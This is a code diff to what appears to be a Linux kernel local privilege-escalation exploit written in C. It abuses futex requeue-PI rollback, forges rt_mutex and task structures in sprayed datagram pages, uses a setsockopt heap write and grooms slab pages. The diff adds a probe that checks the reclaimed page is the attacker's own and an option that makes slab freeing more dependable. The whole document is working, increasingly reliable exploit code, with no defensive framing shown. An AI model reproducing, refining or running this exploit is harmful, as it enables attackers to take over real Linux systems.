@@ -66,6 +66,8 @@ static int g_oracle_mode = 0;  /* 1: phprio=0 (skip setprio) 2: setprio early-ex
 static int g_trig_delay_ms = 0; /* delay in trigger thread after stamp before sched_setattr */
 static int g_s3_waiter_cpu = 2; /* waiter thread T CPU (default 2) */
 static int g_s3_drain_loops = 8; /* getpid drain loops before stamping */
+static int g_verify_s = 0;      /* safe owner=0 probe: verify page S is ours before oracle */
+static int g_keep_partial = 0;  /* leave 1 pre sleeper per slab (keep nr_partial>=min_partial) */
 static int g_hold = 0;
 static int g_leak_cpu_set = 0;
 static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
@@ -466,6 +468,24 @@ static uint64_t g_s3_stamp[0x108 / 8] __attribute__((aligned(16)));
 static uint64_t g_s3_lock_addr, g_s3_pc, g_s3_right, g_s3_left, g_s3_task;
 static volatile int g_s3_prio = 139;
 static int g_s3_s0 = -1;
+/* Round state: probe round uses (wait,target,chain); oracle round uses the
+ * *_2 words so leftover probe threads (parked waiter / blocked owner on the
+ * probe chain futex) never alias the oracle futexes. */
+static uint32_t g_s3_wait2, g_s3_target2, g_s3_chain2;
+static volatile int g_s3_park = 0; /* waiter parks in pause() once probe verified */
+static uint32_t *g_s3_pwait = &g_s3_wait;
+static uint32_t *g_s3_ptarget = &g_s3_target;
+static uint32_t *g_s3_pchain = &g_s3_chain;
+
+static void s3_reset_round(uint32_t *w, uint32_t *t, uint32_t *c) {
+    g_s3_pwait = w; g_s3_ptarget = t; g_s3_pchain = c;
+    *w = 0; *t = 0; *c = 0;
+    g_s3_t_tid = -1;
+    g_s3_t_ready = 0; g_s3_f_started = 0; g_s3_t_waiting = 0;
+    g_s3_stamped = 0; g_s3_trig_done = 0; g_s3_trig_ret = 0; g_s3_trig_errno = 0;
+    g_s3_wait_ret = 0; g_s3_wait_errno = 0;
+    g_s3_park = 0;
+}
 
 static void s3_put_lock(uint8_t *pg, uint64_t S, uint32_t lo, uint64_t owner, uint32_t phprio) {
     uint64_t lock = S + lo, ph = lock + S3_PH_OFF;
@@ -554,6 +574,10 @@ static void s3o_build_payload(uint8_t *pg, uint64_t S) {
         *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_TOP_TASK_OFF) = S + S3O_A_OFF;
     }
     /* old sched_class dummy: [S+0xC00+0x90] == 0 (memset) */
+    /* safe probe lock (owner=0) so a marker-style chain can confirm page S
+     * is our dgram before any owner>1 path/struct deref is attempted */
+    if (g_verify_s)
+        s3_put_lock(pg, S, S3_LOCK0, 0, 0);
     /* oracle lock: owner = P = S, ph->prio = 200 */
     s3_put_lock(pg, S, S3O_OLOCK_OFF, S + S3O_OWNER_OFF, phprio);
     /* ph->pi_tree_entry.__rb_parent_color = &ph->pi_tree_entry (RB_CLEAR_NODE):
@@ -601,7 +625,7 @@ static void *s3_waiter_fn(void *arg) {
     g_s3_t_tid = tid;
     int fd = socket(AF_INET, SOCK_DGRAM, 0);
     s3_block_signals();
-    if (futex6(&g_s3_chain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
+    if (futex6(g_s3_pchain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
         printf("[s3] waiter LOCK_PI(chain) failed errno=%d\n", errno);
         return NULL;
     }
@@ -612,8 +636,8 @@ static void *s3_waiter_fn(void *arg) {
     clock_gettime(CLOCK_MONOTONIC, &ts);
     ts.tv_sec += 2;
     __atomic_store_n(&g_s3_t_waiting, 1, __ATOMIC_RELEASE);
-    long wr = futex6(&g_s3_wait, 11 /*WAIT_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
-                     0, &ts, &g_s3_target, 0);
+    long wr = futex6(g_s3_pwait, 11 /*WAIT_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     0, &ts, g_s3_ptarget, 0);
     g_s3_wait_ret = (int)wr;
     g_s3_wait_errno = errno;
     /* CMP_REQUEUE_PI rollback left this task's pi_blocked_on pointing at the
@@ -632,7 +656,11 @@ static void *s3_waiter_fn(void *arg) {
     s3_build_stamp(g_s3_lock_addr);
     setsockopt(fd, 0 /*IPPROTO_IP*/, 43 /*MCAST_BLOCK_SOURCE*/, g_s3_stamp, 0x108);
     __atomic_store_n(&g_s3_stamped, 1, __ATOMIC_RELEASE);
-    for (;;) s3_cpu_relax();
+    for (;;) {
+        if (__atomic_load_n(&g_s3_park, __ATOMIC_ACQUIRE))
+            for (;;) pause(); /* probe done: sleep so CPU2 is free for next round */
+        s3_cpu_relax();
+    }
     return NULL;
 }
 
@@ -645,13 +673,13 @@ static void *s3_owner_fn(void *arg) {
     a.sched_policy = 0; /* SCHED_NORMAL */
     a.sched_nice = 0;
     syscall(__NR_sched_setattr, (int)syscall(__NR_gettid), &a, 0);
-    if (futex6(&g_s3_target, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
+    if (futex6(g_s3_ptarget, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
         printf("[s3] owner LOCK_PI(target) failed errno=%d\n", errno);
         return NULL;
     }
     while (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) usleep(200);
     __atomic_store_n(&g_s3_f_started, 1, __ATOMIC_RELEASE);
-    futex6(&g_s3_chain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0); /* blocks */
+    futex6(g_s3_pchain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0); /* blocks */
     for (;;) sleep(1);
     return NULL;
 }
@@ -795,18 +823,115 @@ static int stage3_oracle(uint64_t S) {
     uint8_t *buf = malloc(SPRAY_LEN);
     if (!buf) return 1;
     g_s3_s0 = -1;
+    pin_cpu(1);
+    if (g_verify_s) {
+        /* ---- pre-flight: safe owner=0 chain must write ph.r=W into S ----
+         * If S is not our dgram page the chain only spins on the fake lock
+         * (trigger hang) -> PROBE_FAIL + _exit(5), no panic, no oracle. */
+        int saved_delay = g_trig_delay_ms;
+        g_trig_delay_ms = 0;
+        s3_reset_round(&g_s3_wait, &g_s3_target, &g_s3_chain);
+        g_s3_lock_addr = S + S3_LOCK0;
+        g_s3_pc = S + S3_P_OFF;
+        g_s3_right = g_s3_left = 0;
+        g_s3_task = 0;
+        g_s3_prio = 139;
+        printf("[s3p] verify probe: S=%#llx lock=%#llx owner=0 t=%llums\n",
+               (unsigned long long)S, (unsigned long long)(S + S3_LOCK0),
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        pthread_t pt, pf, pg;
+        pthread_create(&pt, NULL, s3_waiter_fn, NULL);
+        for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE); i++)
+            usleep(1000);
+        if (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) {
+            printf("[s3p] PROBE_FAIL waiter not ready\n");
+            fflush(stdout);
+            free(buf);
+            return 2;
+        }
+        pthread_create(&pf, NULL, s3_owner_fn, NULL);
+        for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE); i++)
+            usleep(1000);
+        if (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE)) {
+            printf("[s3p] PROBE_FAIL owner not started\n");
+            fflush(stdout);
+            free(buf);
+            return 2;
+        }
+        for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_waiting, __ATOMIC_ACQUIRE); i++)
+            usleep(1000);
+        usleep(20000);
+        pthread_create(&pg, NULL, s3_trigger_fn, NULL);
+        errno = 0;
+        long prr = futex6(&g_s3_wait, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                          1, (void *)1, &g_s3_target, 0);
+        int prre = errno;
+        printf("[s3p] CMP_REQUEUE_PI ret=%ld errno=%d t=%llums\n", prr, prre,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        for (int i = 0; i < 8000 && !__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE); i++)
+            usleep(1000);
+        if (!__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE)) {
+            printf("[s3p] PROBE_FAIL stamp timeout t=%llums (exit 5)\n",
+                   (unsigned long long)(now_ms() - g_t0));
+            fflush(stdout);
+            usleep(20000);
+            _exit(5);
+        }
+        for (int i = 0; i < 1500 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
+            usleep(1000);
+        if (!__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE)) {
+            printf("[s3p] PROBE_FAIL trigger hang => S page NOT ours (exit 5) t=%llums\n",
+                   (unsigned long long)(now_ms() - g_t0));
+            fflush(stdout);
+            usleep(20000);
+            _exit(5);
+        }
+        printf("[s3p] probe trigger done=%d ret=%d errno=%d t=%llums\n",
+               __atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE), g_s3_trig_ret,
+               g_s3_trig_errno, (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        int phit = 0;
+        for (int pass = 0; pass < 2 && phit < 8; pass++) {
+            int ns = pass ? g_spray_socks : g_burst_socks;
+            for (int i = 0; i < ns; i++) {
+                int fd = pass ? g_sv[i][1] : g_bv[i][1];
+                ssize_t n = recv(fd, buf, SPRAY_LEN, MSG_PEEK | MSG_DONTWAIT);
+                if (n != (ssize_t)SPRAY_LEN) continue;
+                uint64_t pr = *(uint64_t *)(buf + S3_LOCK0 + S3_PH_OFF + 8);
+                if (pr) {
+                    printf("[s3p] PROBE_HIT %s[%d] ph_right=%#llx t=%llums\n",
+                           pass ? "spray" : "burst", i, (unsigned long long)pr,
+                           (unsigned long long)(now_ms() - g_t0));
+                    fflush(stdout);
+                    phit++;
+                    if (phit >= 8) break;
+                }
+            }
+        }
+        if (!phit) {
+            printf("[s3p] PROBE_FAIL chain returned but no write in S (exit 6) t=%llums\n",
+                   (unsigned long long)(now_ms() - g_t0));
+            fflush(stdout);
+            usleep(20000);
+            _exit(6);
+        }
+        printf("[s3p] PROBE_OK S is ours (hits=%d) -> park probe waiter, run oracle t=%llums\n",
+               phit, (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        g_s3_park = 1;
+        usleep(100000);
+        g_trig_delay_ms = saved_delay;
+    }
+    /* ---- oracle round: fresh futex words so the parked probe trio is inert ---- */
+    s3_reset_round(&g_s3_wait2, &g_s3_target2, &g_s3_chain2);
     g_s3_lock_addr = S + S3O_OLOCK_OFF;
     g_s3_pc = S + S3_P_OFF;
     g_s3_right = 0;
     g_s3_left = 0;
     g_s3_task = S + S3O_A_OFF;
     g_s3_prio = (g_oracle_mode == 3) ? 120 : 139;
-    g_s3_wait = g_s3_target = g_s3_chain = 0;
-    g_s3_t_ready = g_s3_f_started = g_s3_t_waiting = 0;
-    g_s3_stamped = g_s3_trig_done = g_s3_trig_ret = g_s3_trig_errno = 0;
-    g_s3_wait_ret = g_s3_wait_errno = 0;
-    g_s3_t_tid = -1;
-    pin_cpu(1);
     printf("[s3o] oracle(mode=%d): S=%#llx P=%#llx A=%#llx lock=%#llx ph=%#llx pc=%#llx oldcls=%#llx\n",
            g_oracle_mode,
            (unsigned long long)S, (unsigned long long)(S + S3O_OWNER_OFF),
@@ -838,8 +963,8 @@ static int stage3_oracle(uint64_t S) {
     usleep(20000);
     pthread_create(&th_g, NULL, s3_trigger_fn, NULL);
     errno = 0;
-    long rr = futex6(&g_s3_wait, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
-                     1, (void *)1, &g_s3_target, 0);
+    long rr = futex6(&g_s3_wait2, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     1, (void *)1, &g_s3_target2, 0);
     int rre = errno;
     printf("[s3o] CMP_REQUEUE_PI ret=%ld errno=%d t=%llums\n", rr, rre,
            (unsigned long long)(now_ms() - g_t0));
@@ -1118,6 +1243,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--drain-loops") && i + 1 < argc) g_s3_drain_loops = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--prefill") && i + 1 < argc) g_prefill = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--verify")) g_verify_s = 1;
+        else if (!strcmp(argv[i], "--keep-partial")) g_keep_partial = 1;
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
@@ -1315,7 +1442,20 @@ int main(int argc, char **argv) {
      * -> S returns to buddy (LIFO head). */
     uint64_t tfree = now_ms();
     int pre_n_actual = post_start;
-    kill_reap_seq(pids, pre_n_actual);
+    if (g_keep_partial) {
+        /* Keep one sleeper alive per pre slab so the node partial list stays
+         * >= mm_cachep min_partial; then freeing S's slab in wave2 hits the
+         * discard_slab() path deterministically (returns S to buddy). */
+        for (int i = 0; i < pre_n_actual; i++) {
+            if ((i % (int)MM_OBJS) == (int)MM_OBJS - 1) continue;
+            if (pids[i] <= 0) continue;
+            kill(pids[i], SIGKILL);
+            waitpid(pids[i], NULL, 0);
+            pids[i] = -1;
+        }
+    } else {
+        kill_reap_seq(pids, pre_n_actual);
+    }
     printf("[rc] wave1 (pre) reaped %d t=%llums (%llums)\n", pre_n_actual,
            (unsigned long long)(now_ms() - t0),
            (unsigned long long)(now_ms() - tfree));
